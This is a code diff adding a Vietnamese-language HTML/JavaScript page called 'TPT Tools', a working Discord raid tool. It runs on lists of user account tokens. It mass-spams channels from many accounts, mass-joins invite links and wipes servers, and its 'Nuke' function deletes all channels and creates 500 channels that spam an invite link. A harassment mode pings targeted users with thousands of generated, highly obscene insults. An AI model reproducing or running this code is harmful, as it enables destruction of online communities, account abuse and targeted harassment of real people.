@@ -1,0 +1,473 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>TPT Tools</title>
+<style>
+@import url('https://fonts.googleapis.com/css2?family=Outfit:wght@400;600;800&display=swap');
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:'Outfit',sans-serif;background:#09090b;color:#e4e4e7;min-height:100vh;padding:20px;background-image:radial-gradient(circle at 50% -20%,#4c1d95 0%,transparent 50%)}
+.container{max-width:1000px;margin:0 auto}
+h1{text-align:center;background:linear-gradient(to right,#a78bfa,#f472b6,#38bdf8);-webkit-background-clip:text;color:transparent;margin-bottom:6px;font-size:36px;font-weight:800;text-transform:uppercase;letter-spacing:1px}
+.subtitle{text-align:center;color:#a1a1aa;margin-bottom:24px;font-size:14px}
+.tabs{display:flex;gap:6px;margin-bottom:20px;background:#18181b;padding:6px;border-radius:14px;border:1px solid #27272a;flex-wrap:wrap}
+.tab{padding:12px 18px;background:transparent;border:none;color:#a1a1aa;font-size:14px;font-weight:600;cursor:pointer;border-radius:10px;transition:.3s;flex:1}
+.tab:hover{color:#fff;background:#27272a}
+.tab.active{color:#fff;background:linear-gradient(135deg,#8b5cf6,#d946ef)}
+.tab-content{display:none;animation:f .3s ease}
+.tab-content.active{display:block}
+@keyframes f{from{opacity:0;transform:translateY(5px)}to{opacity:1;transform:translateY(0)}}
+.card{background:#18181b;border:1px solid #27272a;border-radius:16px;padding:20px;margin-bottom:16px}
+.card h2{font-size:16px;color:#e4e4e7;margin-bottom:14px;display:flex;align-items:center;gap:10px;font-weight:600}
+.card h2 .num{background:#27272a;color:#a78bfa;width:28px;height:28px;border-radius:8px;display:inline-flex;align-items:center;justify-content:center;font-size:13px;font-weight:800}
+input[type=file]{width:100%;padding:14px;background:#09090b;border:2px dashed #3f3f46;border-radius:12px;color:#e4e4e7;font-size:14px;cursor:pointer;transition:.3s;font-family:inherit}
+input[type=file]:hover{border-color:#8b5cf6}
+input[type=file]::file-selector-button{background:#8b5cf6;color:#fff;border:none;padding:8px 16px;border-radius:8px;cursor:pointer;margin-right:14px;font-weight:600;font-family:inherit}
+textarea,input[type=text],input[type=number]{width:100%;padding:14px;background:#09090b;border:1px solid #3f3f46;border-radius:10px;color:#e4e4e7;font-family:inherit;font-size:14px;transition:.3s}
+textarea:focus,input:focus{outline:none;border-color:#8b5cf6}
+textarea{min-height:100px;resize:vertical}
+.hint{font-size:12px;color:#71717a;margin-top:8px;display:block}
+.tcount{margin-top:10px;padding:10px 14px;background:#09090b;border:1px solid #10b981;border-radius:8px;font-size:13px;color:#34d399;font-weight:600}
+.row{display:flex;gap:12px}
+.row>*{flex:1}
+button.action{width:100%;padding:16px;background:linear-gradient(135deg,#8b5cf6,#d946ef);border:none;border-radius:12px;color:#fff;font-size:16px;font-weight:800;cursor:pointer;margin-top:12px;transition:.2s;text-transform:uppercase;letter-spacing:1px}
+button.action:hover:not(:disabled){transform:translateY(-2px)}
+button.action:disabled{background:#27272a;color:#52525b;cursor:not-allowed}
+button.stop-btn{width:100%;padding:16px;background:#e11d48;border:none;border-radius:12px;color:#fff;font-size:16px;font-weight:800;cursor:pointer;margin-top:14px;text-transform:uppercase}
+button.nuke-btn{background:linear-gradient(135deg,#dc2626,#991b1b)}
+button.nuke-btn:hover:not(:disabled){box-shadow:0 0 20px rgba(220,38,38,0.5)}
+#log{background:#000;border:1px solid #27272a;border-radius:12px;padding:14px;height:300px;overflow-y:auto;font-family:'Consolas',monospace;font-size:13px;line-height:1.6}
+.log-line{margin-bottom:4px;word-break:break-all;border-bottom:1px solid #18181b;padding-bottom:4px}
+.log-ok{color:#34d399}.log-err{color:#fb7185}.log-warn{color:#fbbf24}.log-info{color:#38bdf8}
+.log-time{color:#52525b;margin-right:8px}
+.stats{display:flex;gap:10px;margin-bottom:14px;flex-wrap:wrap}
+.stat-box{flex:1;min-width:80px;background:#09090b;border:1px solid #27272a;padding:12px;border-radius:12px;text-align:center}
+.stat-box .val{font-size:24px;font-weight:800}
+.stat-box .lbl{font-size:11px;color:#71717a;margin-top:4px;text-transform:uppercase}
+.stat-ok .val{color:#34d399}.stat-fail .val{color:#fb7185}.stat-rl .val{color:#fbbf24}.stat-kick .val{color:#f43f5e}
+</style>
+</head>
+<body>
+<div class="container">
+<h1>TPT TOOLS</h1>
+<p class="subtitle">Spam • Nhây • Build • Join • Nuke</p>
+<div class="card">
+  <h2><span class="num">1</span> Upload tokens.txt</h2>
+  <input type="file" id="tokenFile" accept=".txt">
+  <p class="hint">Mỗi dòng 1 token Discord.</p>
+  <div class="tcount" id="tokenCount" style="display:none"></div>
+</div>
+<div class="tabs">
+  <button class="tab active" data-tab="tab-custom">📝 Spam</button>
+  <button class="tab" data-tab="tab-nhay">🔥 Nhây</button>
+  <button class="tab" data-tab="tab-build">🛠️ Build</button>
+  <button class="tab" data-tab="tab-join">🚪 Join</button>
+  <button class="tab" data-tab="tab-nuke">💣 Nuke</button>
+</div><div class="tab-content active" id="tab-custom">
+  <div class="card">
+    <h2><span class="num">2</span> Nội dung</h2>
+    <textarea id="content" placeholder="Mỗi dòng 1 câu..."></textarea>
+  </div>
+  <div class="card">
+    <h2><span class="num">3</span> Cấu hình</h2>
+    <div class="row">
+      <div><label class="hint">Delay</label><input type="text" id="delay" value="1s"></div>
+      <div><label class="hint">Channel</label><input type="text" id="channel" placeholder="ID hoặc Link"></div>
+    </div>
+    <p class="hint" style="margin-top:10px">Msg/token: <input type="number" id="perToken" value="10" min="1" max="1000" style="width:80px;display:inline-block;padding:6px"></p>
+  </div>
+  <button id="startBtn" class="action" disabled>▶ BẮT ĐẦU SPAM</button>
+</div>
+
+<div class="tab-content" id="tab-nhay">
+  <div class="card">
+    <h2><span class="num">2</span> Nhây Tục</h2>
+    <label class="hint">ID người cần tag (mỗi dòng 1 ID)</label>
+    <textarea id="targetIds" placeholder="123456789012345678" style="min-height:80px"></textarea>
+    <div class="row" style="margin-top:12px">
+      <div><label class="hint">Delay</label><input type="text" id="delayNhay" value="1s"></div>
+      <div><label class="hint">Channel</label><input type="text" id="channelNhay" placeholder="ID hoặc Link"></div>
+    </div>
+    <p class="hint" style="margin-top:10px">Msg/token: <input type="number" id="perTokenNhay" value="10" min="1" max="1000" style="width:80px;display:inline-block;padding:6px"></p>
+  </div>
+  <button id="startBtnNhay" class="action" disabled>▶ BẮT ĐẦU NHÂY</button>
+</div>
+
+<div class="tab-content" id="tab-build">
+  <div class="card">
+    <h2><span class="num">2</span> Build Server</h2>
+    <label class="hint">ID Server cần Build</label>
+    <input type="text" id="buildServerInput" placeholder="https://discord.com/channels/123456/...">
+    <label class="hint" style="margin-top:14px">Ảnh Avatar Server (Tải từ máy lên)</label>
+    <input type="file" id="buildAvatarFile" accept="image/*">
+    <p class="hint">Tool dùng token đầu tiên. Xóa kênh cũ và tạo lại cấu trúc cơ bản.</p>
+  </div>
+  <button id="startBtnBuild" class="action" disabled>🛠️ BUILD SERVER</button>
+</div>
+
+<div class="tab-content" id="tab-join">
+  <div class="card">
+    <h2><span class="num">2</span> Join Server</h2>
+    <label class="hint">Link mời (Invite Link)</label>
+    <input type="text" id="joinServerInput" placeholder="https://discord.gg/...">
+  </div>
+  <button id="startBtnJoin" class="action" disabled>🚪 JOIN VÀO SERVER</button>
+</div>
+
+<div class="tab-content" id="tab-nuke">
+  <div class="card">
+    <h2><span class="num">2</span> Nuke Server (Xóa & Phá)</h2>
+    <label class="hint">ID Server (Dùng token Admin)</label>
+    <input type="text" id="nukeServerInput" placeholder="https://discord.com/channels/123456/...">
+    
+    <label class="hint" style="margin-top:14px">Link mời cần treo vào các kênh</label>
+    <input type="text" id="nukeInviteLink" value="https://discord.gg/gE6hqcZSy">
+    
+    <label class="hint" style="margin-top:14px">Tên Kênh Chat sẽ tạo</label>
+    <input type="text" id="nukeChannelName" value="💣THIÊN TRẦN NUKE X TIENDAT💣">
+    
+    <label class="hint" style="margin-top:14px">Ảnh Avatar Server (Tải từ máy lên)</label>
+    <input type="file" id="nukeAvatarFile" accept="image/*">
+
+    <p class="hint" style="color:#fbbf24; margin-top:14px">⚠️ Sẽ đổi tên, đổi avatar, xóa SẠCH tất cả kênh (chat + voice), tạo 500 kênh chat với tên ở trên và spam link vào từng kênh. Token phải có quyền Admin!</p>
+  </div>
+  <button id="startBtnNuke" class="action nuke-btn" disabled>💣 BẮT ĐẦU NUKE</button>
+</div>
+
+<button id="stopBtn" class="stop-btn" style="display:none">■ DỪNG</button>
+
+<div class="card" style="margin-top:20px">
+  <h2>📊 Trạng thái</h2>
+  <div class="stats">
+    <div class="stat-box stat-ok"><div class="val" id="statOk">0</div><div class="lbl">OK</div></div>
+    <div class="stat-box stat-fail"><div class="val" id="statFail">0</div><div class="lbl">Lỗi</div></div>
+    <div class="stat-box stat-rl"><div class="val" id="statRl">0</div><div class="lbl">RL</div></div>
+    <div class="stat-box stat-kick"><div class="val" id="statKick">0</div><div class="lbl">Die</div></div>
+  </div>
+  <div id="log"></div>
+</div>
+</div>
+
+<script>let tokens=[],running=false,stats={ok:0,fail:0,rl:0,kick:0},usedLines=new Set(),allLines=[];
+let buildAvatarB64=null, nukeAvatarB64=null;
+const CONCURRENCY=32;
+const UA='Mozilla/5.0';
+
+// ===== POOL NHÂY =====
+const PRE=["địt mẹ","địt cụ","đụ mẹ","vãi lồn","chó chết","óc chó","súc sinh","phò","đĩ","chó hoang","mẹ kiếp","cặc mẹ","lồn mẹ","đéo mẹ","chó đẻ","súc vật","cặn bã","rác rưởi","thằng khốn","con khốn","thằng mặt lồn","con cặc","đầu buồi","thằng chó rách"];
+const N=["m","mày","tổ tiên nhà m","cái mặt lồn m","con mẹ m","cả dòng họ nhà m","cái lồn m","cái đầu buồi m","cái mồm thối m","bố mẹ m","ông bà m","con đĩ m","thằng chó m","con phò m","cái nồi cơm m"];
+const MID=["ngu như bò","nhục vãi lồn","dơ bẩn như chó hoang","vô học đéo ai bằng","hạ đẳng đéo ra gì","rác rưởi xã hội","đéo ai thương","sống như con giun","mặt dày đéo biết nhục","thối tha như cống rãnh","bố láo đéo ai chịu nổi","mất dạy đéo có não","đéo biết nhục là gì","tởm lợm đéo tả nổi","ghê tởm như bãi rác","đáng khinh đéo ai muốn nhìn","hèn hạ đéo ra gì","thua cả con chó","ăn cơm thừa uống nước cặn","rác công cộng","cặn bã xã hội","bãi rác di động","thứ vô dụng đéo ai cần","đéo có não","não tép đéo biết nghĩ","đần độn như bò","ngu độn đéo cứu được","chậm tiến đéo ai ưa","óc chó đéo khác gì con vật","chỉ đáng làm phân bón","đéo đáng tồn tại","sống phí cơm","đẻ ra để sủa"];
+const SUF=["","lắm","vãi lồn","vãi cặc","cực kỳ","đéo tả nổi","không thể tả","thấy tởm vãi lồn","nhục đéo chịu được","khiến người ta kinh tởm","đéo ai muốn nhìn","làm tao buồn nôn","đéo đáng sống","chỉ đáng vứt sọt rác","nên cút mẹ m đi","nên biến mẹ m đi","đéo xứng đáng tồn tại","đéo ai thương m đâu","sủa nữa đi con chó","câm mẹ mồm vào","liếm đít tao đi"];
+const EXTRA=["và đéo ai cần m","và m nên cút","và m đéo đáng sống","và m chỉ là rác","và cả đời m chỉ là rác","và m đéo khác gì con chó","và m nên tự xem lại mình","và m nên biến mẹ m đi","và đừng để tao thấy mặt m nữa","và tao khinh m vãi lồn","và m là súc vật","và m thua cả cái bao cao su rách"];
+
+function generatePool(){
+  const set=new Set(["địt mẹ m ngon lắm","câm mẹ mồm vào con chó","m là cái thứ rác rưởi đéo ai cần","địt cụ mày óc chó vãi lồn","mặt lồn mày đéo bằng cái lỗ đít tao","sủa nữa đi con chó đẻ","đầu buồi m đéo có não","m thua cả cái bao cao su rách"]);
+  for(const p of PRE)for(const n of N)for(const m of MID)for(const s of SUF){
+    const core=p+" "+n+" "+m+(s?" "+s:""); if(core.length>200)continue; set.add(core);
+    if(Math.random()<0.5){const e=EXTRA[Math.floor(Math.random()*EXTRA.length)];const full=core+" "+e;if(full.length<240)set.add(full)}
+  }
+  allLines=[...set].map(l => l + " :}");
+}
+
+function log(msg,type='info'){
+  const el=document.getElementById('log'),t=new Date().toLocaleTimeString('vi-VN'),d=document.createElement('div');
+  d.className='log-line log-'+type; d.innerHTML=`<span class="log-time">[${t}]</span>${String(msg).replace(/</g,'&lt;').replace(/>/g,'&gt;')}`;
+  el.appendChild(d);el.scrollTop=el.scrollHeight; if(el.children.length>300)el.removeChild(el.firstChild);
+}
+function updateStats(){for(const k of ['ok','fail','rl','kick'])document.getElementById('stat'+k[0].toUpperCase()+k.slice(1)).textContent=stats[k]}
+function sleep(ms){return new Promise(r=>setTimeout(r,ms))}
+function parseChannel(raw){raw=(raw||'').trim();const m=raw.match(/\/channels\/\d+\/(\d+)/);return m?m[1]:(/^\d+$/.test(raw)?raw:null)}
+function parseChannels(raw){return raw.split(/[\n,;]+/).map(parseChannel).filter(Boolean)}
+function abortSignal(ms){const c=new AbortController();setTimeout(()=>c.abort(),ms);return c.signal}
+function getDelayMs(s){const m=(s||'').match(/^([\d.]+)(ms|s|m)?$/);if(!m)return 1000;let v=parseFloat(m[1]);const u=m[2]||'s';if(u==='ms')v/=1000;else if(u==='m')v*=60;return v*1000}
+
+// ===== SEND & WORKERS =====
+async function sendMessage(token,channelId,content,idx){
+  const url=`https://discord.com/api/v10/channels/${channelId}/messages`,nonce=String(Date.now())+String(Math.floor(Math.random()*9000)+1000);
+  try{
+    const res=await fetch(url,{method:'POST',signal:abortSignal(4000),headers:{'Authorization':token,'Content-Type':'application/json','Accept':'*/*','User-Agent':UA,'Origin':'https://discord.com'},body:JSON.stringify({content,tts:false,nonce})});
+    if(res.status===200||res.status===201){stats.ok++;updateStats();log(`✅ [${idx}] ${content.substring(0,50)}`,'ok');return{status:'ok'}}
+    if(res.status===429){const d=await res.json().catch(()=>({}));const r=(d.retry_after||1)*1000;stats.rl++;updateStats();log(`⚠️ [${idx}] RL ${(r/1000).toFixed(1)}s`,'warn');return{status:'rl',retry:r}}
+    if(res.status===401){stats.kick++;updateStats();log(`💀 [${idx}] DIE`,'err');return{status:'kick'}}
+    stats.fail++;updateStats();log(`❌ [${idx}] ${res.status}`,'err');return{status:'err'};
+  }catch(e){stats.fail++;updateStats();log(`❌ [${idx}] NET`,'err');return{status:'err'}}
+}
+
+function nextNhay(tid){
+  if(usedLines.size>=allLines.length){usedLines.clear();log('🔄 Reset pool','warn')}
+  let line,tries=0;
+  do{line=allLines[Math.floor(Math.random()*allLines.length)];tries++}while(usedLines.has(line)&&tries<80);
+  if(usedLines.has(line))for(const l of allLines){if(!usedLines.has(l)){line=l;break}}
+  usedLines.add(line);
+  return `<@${tid}> ${line}`;
+}
+
+async function turboWorker(token,idx,cfg,pickContent){
+  let sent=0,active=0,stopped=false,burst=0;
+  const delayMs=getDelayMs(cfg.delay),chans=cfg.channels; let chIdx=0;
+  return new Promise(resolve=>{
+    const tryLaunch=()=>{
+      if(stopped||!running){if(active===0){stopped=true;resolve()}return}
+      if(sent>=cfg.perToken){if(active===0)resolve();return}
+      while(active<CONCURRENCY&&sent<cfg.perToken){
+        const content=pickContent(); if(content===null){stopped=true;break}
+        const ch=chans[chIdx%chans.length];chIdx++;
+        const myIdx=`${idx}.${sent+1}`; sent++;active++;burst++;
+        (async()=>{
+          const r=await sendMessage(token,ch,content,myIdx); active--;
+          if(r.status==='kick'){stopped=true;resolve();return}
+          if(r.status==='rl'){await sleep(r.retry+100)}
+          else if(burst>=12){burst=0;await sleep(350+Math.random()*200)}
+          else {await sleep(delayMs+Math.random()*50)}
+          tryLaunch();
+        })();
+      }
+    };
+    tryLaunch();
+  });
+}
+
+async function runSend(workerFn,cfg,label){
+  running=true;stats={ok:0,fail:0,rl:0,kick:0};updateStats();
+  document.querySelectorAll('button.action').forEach(b=>b.disabled=true);
+  document.getElementById('stopBtn').style.display='block';
+  log(`🚀 [${label}] ${tokens.length}×${cfg.perToken}`,'info');
+  await Promise.allSettled(tokens.map((t,i)=>workerFn(t,i+1,cfg)));
+  log(running?'🏁 XONG':'🛑 Dừng',running?'info':'warn');
+  running=false;
+  document.querySelectorAll('button.action').forEach(b=>b.disabled=false);
+  document.getElementById('stopBtn').style.display='none';checkReadyAll();
+}
+
+// ===== BUILD SERVER =====
+async function buildServer() {
+  const token = tokens[0];
+  if (!token) return log('❌ Không có token!', 'err');
+  const rawInput = document.getElementById('buildServerInput').value.trim();
+  const match = rawInput.match(/\/channels\/(\d+)/);
+  const guildId = match ? match[1] : rawInput;
+  if (!guildId || !/^\d+$/.test(guildId)) return log('❌ ID server không hợp lệ', 'err');
+
+  running = true; document.getElementById('startBtnBuild').disabled = true;
+  document.getElementById('stopBtn').style.display = 'block';
+  log(`🛠️ Bắt đầu Build Server: ${guildId}...`, 'info');
+  const headers = { 'Authorization': token, 'Content-Type': 'application/json', 'User-Agent': UA };
+
+  try {
+    if (buildAvatarB64) {
+      log('🖼️ Đang đổi Avatar...', 'info');
+      await fetch(`https://discord.com/api/v10/guilds/${guildId}`, { method: 'PATCH', headers, body: JSON.stringify({ icon: buildAvatarB64 }) });
+    }
+
+    await fetch(`https://discord.com/api/v10/guilds/${guildId}`, { method: 'PATCH', headers, body: JSON.stringify({ name: 'Đào tạo các nhà vua' }) });
+
+    log('🗑️ Đang xóa kênh cũ...', 'info');
+    const rChan = await fetch(`https://discord.com/api/v10/guilds/${guildId}/channels`, { headers });
+    const channels = await rChan.json();
+    for (let ch of channels) {
+      if ([0, 2, 4].includes(ch.type)) { await fetch(`https://discord.com/api/v10/channels/${ch.id}`, { method: 'DELETE', headers }); await sleep(300); }
+    }
+
+    log('✨ Đang tạo kênh mới...', 'info');
+    const C = async (name, type, parent_id = null) => { 
+      const body = { name, type }; 
+      if(parent_id) body.parent_id = parent_id;
+      const res = await fetch(`https://discord.com/api/v10/guilds/${guildId}/channels`, { method: 'POST', headers, body: JSON.stringify(body) }); 
+      await sleep(300); return await res.json();
+    };
+
+    await C('chan', 0); await C('☆〜welcome', 0); await C('☆〜goodbye', 0);
+    const catChat = await C('Kênh Chat', 4); await C('main-chat', 0, catChat.id);
+    const catVoice = await C('Kênh Thoại', 4); await C('Chỗ bá khí', 2, catVoice.id); await C('nơi lạnh nhất lúc này', 2, catVoice.id);
+    const catNoti = await C('noti', 4); await C('☆〜noti・war', 0, catNoti.id); await C('☆〜notification', 0, catNoti.id);
+    const catMainchat = await C('mainchat', 4); await C('☆〜spam・bot', 0, catMainchat.id); await C('☆〜setlove', 0, catMainchat.id); await C('☆〜taixiu', 0, catMainchat.id);
+
+    log('🏁 BUILD SERVER THÀNH CÔNG!', 'ok');
+  } catch (e) { log(`❌ Lỗi Build: ${e.message}`, 'err'); }
+  running = false; document.getElementById('startBtnBuild').disabled = false;
+  document.getElementById('stopBtn').style.display = 'none'; checkReadyAll();
+}
+
+// ===== JOIN SERVER =====
+async function joinServer() {
+  const inviteUrl = document.getElementById('joinServerInput').value.trim();
+  const m = inviteUrl.match(/(?:discord\.gg|discord\.com\/invite)\/([a-zA-Z0-9]+)/);
+  const inviteCode = m ? m[1] : inviteUrl;
+  if (!inviteCode) return log('❌ Link mời không hợp lệ', 'err');
+
+  running = true; stats = { ok: 0, fail: 0, rl: 0, kick: 0 }; updateStats();
+  document.querySelectorAll('button.action').forEach(b => b.disabled = true);
+  document.getElementById('stopBtn').style.display = 'block';
+  log(`🚪 Bắt đầu Join: ${inviteCode}...`, 'info');
+
+  for (let i = 0; i < tokens.length; i++) {
+    if (!running) break;
+    try {
+      const res = await fetch(`https://discord.com/api/v10/invites/${inviteCode}`, { method: 'POST', headers: { 'Authorization': tokens[i], 'User-Agent': UA } });
+      if (res.status === 200) { stats.ok++; updateStats(); log(`✅ [${i+1}] Join OK`, 'ok'); }
+      else if (res.status === 429) { const d = await res.json(); const rt = (d.retry_after || 2) * 1000; stats.rl++; updateStats(); log(`⚠️ [${i+1}] RL ${rt/1000}s`, 'warn'); await sleep(rt); }
+      else { stats.fail++; updateStats(); log(`❌ [${i+1}] Fail (${res.status})`, 'err'); }
+    } catch (e) { stats.fail++; updateStats(); log(`❌ [${i+1}] Net`, 'err'); }
+    await sleep(500);
+  }
+  log('🏁 JOIN XONG', 'ok');
+  running = false; document.querySelectorAll('button.action').forEach(b => b.disabled = false);
+  document.getElementById('stopBtn').style.display = 'none'; checkReadyAll();
+}
+
+// ===== NUKE SERVER =====
+async function nukeServer() {
+  const token = tokens[0];
+  if (!token) return log('❌ Không có token!', 'err');
+  const rawInput = document.getElementById('nukeServerInput').value.trim();
+  const match = rawInput.match(/\/channels\/(\d+)/);
+  const guildId = match ? match[1] : rawInput;
+  if (!guildId || !/^\d+$/.test(guildId)) return log('❌ ID server không hợp lệ', 'err');
+  
+  const inviteLink = document.getElementById('nukeInviteLink').value.trim();
+  const customChannelName = document.getElementById('nukeChannelName').value.trim() || '💣THIÊN TRẦN NUKE X TIENDAT💣';
+  if (!inviteLink) return log('❌ Thiếu link treo!', 'err');
+
+  running = true; stats = { ok: 0, fail: 0, rl: 0, kick: 0 }; updateStats();
+  document.getElementById('startBtnNuke').disabled = true;
+  document.getElementById('stopBtn').style.display = 'block';
+  log(`💣 Bắt đầu NUKE Server: ${guildId}...`, 'warn');
+  
+  const headers = { 'Authorization': token, 'Content-Type': 'application/json', 'User-Agent': UA };
+
+  try {
+    // 1. Đổi Tên Box
+    log(`📝 Đang đổi tên Box thành THIENTRANNUKE X TIENDAT...`, 'info');
+    await fetch(`https://discord.com/api/v10/guilds/${guildId}`, { method: 'PATCH', headers, body: JSON.stringify({ name: 'THIENTRANNUKE X TIENDAT' }) });
+
+    // 2. Đổi Avatar Box
+    if (nukeAvatarB64) {
+      log('🖼️ Đang đổi Avatar Box...', 'info');
+      await fetch(`https://discord.com/api/v10/guilds/${guildId}`, { method: 'PATCH', headers, body: JSON.stringify({ icon: nukeAvatarB64 }) });
+    }
+
+    // 3. Xóa SẠCH kênh cũ (bao gồm cả Voice type 2)
+    log('🗑️ Đang xóa toàn bộ kênh cũ (chat + voice)...', 'info');
+    const rChan = await fetch(`https://discord.com/api/v10/guilds/${guildId}/channels`, { headers });
+    const channels = await rChan.json();
+    for (let ch of channels) {
+      if ([0, 2, 4, 5].includes(ch.type)) { // 0: text, 2: voice, 4: category, 5: announcement
+        await fetch(`https://discord.com/api/v10/channels/${ch.id}`, { method: 'DELETE', headers }); 
+        await sleep(300); 
+      }
+    }
+
+    // 4. Tạo 500 kênh chat + Spam link
+    log(`✨ Đang tạo 500 kênh chat "${customChannelName}" và spam link...`, 'info');
+    let createdCount = 0;
+    const MAX_CHANNELS = 500;
+    
+    while (createdCount < MAX_CHANNELS && running) {
+      const batch = [];
+      for (let i = 0; i < 5; i++) { 
+        if (createdCount + i >= MAX_CHANNELS) break;
+        batch.push(
+          fetch(`https://discord.com/api/v10/guilds/${guildId}/channels`, { 
+            method: 'POST', headers, body: JSON.stringify({ name: customChannelName, type: 0 }) 
+          }).then(async res => {
+            if (res.status === 201) {
+              const data = await res.json();
+              createdCount++; stats.ok++; updateStats();
+              log(`✅ Đã tạo kênh chat (${createdCount}/500)`, 'ok');
+              // Spam link vào kênh vừa tạo
+              await fetch(`https://discord.com/api/v10/channels/${data.id}/messages`, {
+                method: 'POST', headers, body: JSON.stringify({ content: inviteLink })
+              });
+            } else if (res.status === 429) {
+              const d = await res.json(); await sleep((d.retry_after || 1) * 1000);
+            } else {
+              stats.fail++; updateStats();
+            }
+          }).catch(() => { stats.fail++; updateStats(); })
+        );
+      }
+      await Promise.all(batch);
+      await sleep(500); 
+    }
+
+    log(`🏁 NUKE HOÀN TẤT! Đã tạo ${createdCount} kênh chat.`, 'ok');
+  } catch (e) { log(`❌ Lỗi Nuke: ${e.message}`, 'err'); }
+
+  running = false; document.getElementById('startBtnNuke').disabled = false;
+  document.getElementById('stopBtn').style.display = 'none'; checkReadyAll();
+}
+
+// ===== INIT & UI =====
+document.querySelectorAll('.tab').forEach(t=>t.addEventListener('click',()=>{
+  if(running)return;
+  document.querySelectorAll('.tab').forEach(x=>x.classList.remove('active'));
+  document.querySelectorAll('.tab-content').forEach(x=>x.classList.remove('active'));
+  t.classList.add('active');document.getElementById(t.dataset.tab).classList.add('active');
+}));
+
+document.getElementById('tokenFile').addEventListener('change',async e=>{
+  const f=e.target.files[0];if(!f)return;
+  const txt=await f.text();
+  tokens=[...new Set(txt.split('\n').map(t=>t.trim()).filter(t=>t&&!t.startsWith('#')&&/^[\w-]{20,}\.[\w-]{6,}\.[\w-]{25,}$/.test(t)))];
+  const el=document.getElementById('tokenCount');el.style.display='block';el.textContent=`✓ Đã load ${tokens.length} token`;
+  checkReadyAll();
+});
+
+document.getElementById('buildAvatarFile').addEventListener('change', e => {
+  const file = e.target.files[0]; if(!file) return;
+  const reader = new FileReader();
+  reader.onload = (ev) => { buildAvatarB64 = ev.target.result; log(`🖼️ Đã nhận ảnh Avatar Build`, 'ok'); };
+  reader.readAsDataURL(file);
+});
+
+document.getElementById('nukeAvatarFile').addEventListener('change', e => {
+  const file = e.target.files[0]; if(!file) return;
+  const reader = new FileReader();
+  reader.onload = (ev) => { nukeAvatarB64 = ev.target.result; log(`🖼️ Đã nhận ảnh Avatar Nuke`, 'ok'); };
+  reader.readAsDataURL(file);
+});
+
+function checkReadyAll(){
+  const h=tokens.length>0;
+  document.getElementById('startBtn').disabled=!(h&&document.getElementById('content').value.trim()&&document.getElementById('channel').value.trim());
+  document.getElementById('startBtnNhay').disabled=!(h&&document.getElementById('targetIds').value.trim()&&document.getElementById('channelNhay').value.trim());
+  document.getElementById('startBtnBuild').disabled=!(h&&document.getElementById('buildServerInput').value.trim());
+  document.getElementById('startBtnJoin').disabled=!(h&&document.getElementById('joinServerInput').value.trim());
+  document.getElementById('startBtnNuke').disabled=!(h&&document.getElementById('nukeServerInput').value.trim()&&document.getElementById('nukeInviteLink').value.trim()&&document.getElementById('nukeChannelName').value.trim());
+}
+['content','channel','targetIds','channelNhay','buildServerInput','joinServerInput','nukeServerInput','nukeInviteLink','nukeChannelName'].forEach(id=>{
+  const el=document.getElementById(id);if(el)el.addEventListener('input',checkReadyAll)
+});
+
+document.getElementById('startBtn').addEventListener('click',async()=>{
+  const chans=parseChannels(document.getElementById('channel').value);
+  if(!chans.length)return log('❌ Channel','err');
+  const cfg={contents:document.getElementById('content').value.split('\n').map(c=>c.trim()).filter(c=>c),channelId:chans[0],channels:chans,perToken:parseInt(document.getElementById('perToken').value)||10,delay:document.getElementById('delay').value};
+  await runSend((t,i,c)=>turboWorker(t,i,c,()=>c.contents[Math.floor(Math.random()*c.contents.length)]),cfg,'SPAM');
+});
+
+document.getElementById('startBtnNhay').addEventListener('click',async()=>{
+  const tids=document.getElementById('targetIds').value.split('\n').map(x=>x.trim()).filter(x=>/^\d{15,25}$/.test(x));
+  const chans=parseChannels(document.getElementById('channelNhay').value);
+  if(!tids.length||!chans.length)return log('❌ Thiếu ID hoặc Channel','err');
+  const cfg={targetIds:tids,channelId:chans[0],channels:chans,perToken:parseInt(document.getElementById('perTokenNhay').value)||10,delay:document.getElementById('delayNhay').value};
+  if(!allLines.length)generatePool();
+  usedLines.clear(); log(`📚 ${allLines.length} câu`,'info');
+  await runSend((t,i,c)=>turboWorker(t,i,c,()=>{if(usedLines.size>=allLines.length)return null;return nextNhay(c.targetIds[Math.floor(Math.random()*c.targetIds.length)])}),cfg,'NHÂY');
+});
+
+document.getElementById('startBtnBuild').addEventListener('click', buildServer);
+document.getElementById('startBtnJoin').addEventListener('click', joinServer);
+document.getElementById('startBtnNuke').addEventListener('click', nukeServer);
+
+document.getElementById('stopBtn').addEventListener('click',()=>{
+  running=false;log('🛑 Đã dừng','warn');
+});
+
+generatePool();
+log(`📚 Pool: ${allLines.length} câu`,'info');
+checkReadyAll();
+</script>
+</body>
+</html>
